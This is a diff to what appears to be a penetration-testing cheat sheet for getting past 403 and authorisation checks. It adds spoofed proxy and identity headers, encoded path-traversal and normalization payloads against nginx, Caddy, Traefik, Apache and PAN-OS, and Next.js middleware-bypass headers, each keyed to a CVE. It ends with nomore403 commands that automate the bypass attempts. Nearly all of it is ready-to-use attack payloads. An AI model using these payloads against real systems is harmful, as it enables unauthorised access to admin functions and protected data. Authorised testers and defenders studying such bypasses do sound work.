@@ -26,6 +26,10 @@ X-Original-URL: /admin            X-Rewrite-URL: /admin       X-Override-URL: /a
 X-Forwarded-Server: localhost     X-Custom-IP-Authorization: 127.0.0.1
 Referer: https://target/admin     Origin: https://target
 X-Forwarded-Proto: https          Forwarded: for=127.0.0.1;host=localhost
+X-Forwarded-For: a                (unparsable value; authentik CVE-2024-47070)
+X_Forwarded_Email: admin@target   X_Forwarded_User: admin   (underscore smuggling; OAuth2-Proxy CVE-2025-64484)
+Connection: close, X-Forwarded-Host, X-Real-IP              (make the proxy strip its own headers; Fabio/Traefik)
+X-Original-URI: /public-path      (auth_request target confusion; Tinyauth CVE-2026-137182 used X-Original-URL)
 # try also the IPv6/loopback variants: ::1 , 0.0.0.0 , 127.0.0.2 , localhost , 2130706433 (int)
 ```
 
@@ -42,10 +46,32 @@ BASE: /admin
   /public/..%2fadmin   /static/..;/admin   /assets/%2e%2e/admin
 # encoded restricted-char matcher bypass (Traefik CVE-2025-66490 class)
   /prefix%2f..%2fadmin   /p%5c..%5cadmin   /app%00/admin   /app%3b/admin   /app%3f/admin   /app%23/admin
-# encoded backslash upstream (Caddy GHSA-4xrr-hq4w-6vf4 class)
-  /documents%5c..%5cadmin   /do%5ccuments/secret
-# off-by-slash source leak / route confusion (nginx proxy_pass)
-  /static../app/config   /assets../.env   (missing trailing slash on proxy_pass location)
+  /admin%2F      (record example for CVE-2025-66490)
+# glob-escape backslash upstream (Caddy CVE-2026-27585, GHSA-4xrr-hq4w-6vf4): front nginx blocks /secret
+  /secre%5ct/secret.txt
+# nginx alias off-by-slash (location /static without trailing slash, alias /path/static/ with one)
+  /static../settings.py   /assets../.env
+# nginx proxy_pass WITH a URI decodes+normalizes before forwarding (Joshua Rogers, 2025-02-15)
+  /1/x%2F%2E%2E%2Fadmin
+# Apache Confusion (Orange Tsai 2024): <Files> ACL vs mod_proxy/PHP-FPM
+  /admin.php%3Fooo.php
+# front tier exempts a prefix, back tier decodes twice (PAN-OS CVE-2025-0108)
+  /unauth/%252e%252e/php/ztp_gate.php/PAN_help/x.css
+```
+
+## 3b. Framework middleware variants (cvelistV5-verified; see SKILL.md table for versions)
+
+```text
+x-middleware-subrequest: pages/_middleware                         # Next.js < 12.2
+x-middleware-subrequest: middleware            | src/middleware     # 12.2+
+x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware   # 13.2.0+
+GET /dashboard.rsc   RSC: 1                                       # Next.js CVE-2026-44575
+GET /_next/data/<buildId>/<page>.json                              # Next.js CVE-2026-44573 (i18n, locale-less)
+/%61dmin  then  /%2561dmin                                         # Astro CVE-2025-64765 / CVE-2025-66202; middie CVE-2026-22031
+//admin/secret     /docs/%2Finternal/guide                         # Nuxt CVE-2026-147610
+GET http://target/admin HTTP/1.1                                   # absolute-form target, middie CVE-2026-85184
+/admin%2Fsecret.txt                                                # @hono/node-server CVE-2026-29087
+/actuator/env/                                                     # Spring Boot CVE-2026-59414 (trailing slash)
 ```
 
 ## 4. API version / surface downgrade
@@ -116,8 +142,10 @@ race: submit the confirm before the server commits the deny (see godmode-race-co
 ## 9. Automation
 
 ```bash
-# nomore403 — baselines a 40X then replays 8 technique families (verb/header/path/case/encoding)
+# nomore403 — auto-calibrates a 40X baseline then replays verb, header/trust, path/normalization and
+# wire-format families (absolute-uri, hop-by-hop, http-versions); -k picks families, --request-file takes a Burp request
 nomore403 -u https://target/admin
+nomore403 --request-file req.txt -k headers,hop-by-hop,absolute-uri --json
 # dontgo403 / 403jump are equivalents; BypassFuzzer for header+path combos
 # Autorize (Burp): low-priv token as test identity, browse as high-priv, review every "Bypassed!"
 # AuthMatrix (Burp): roles x requests grid for >2 roles
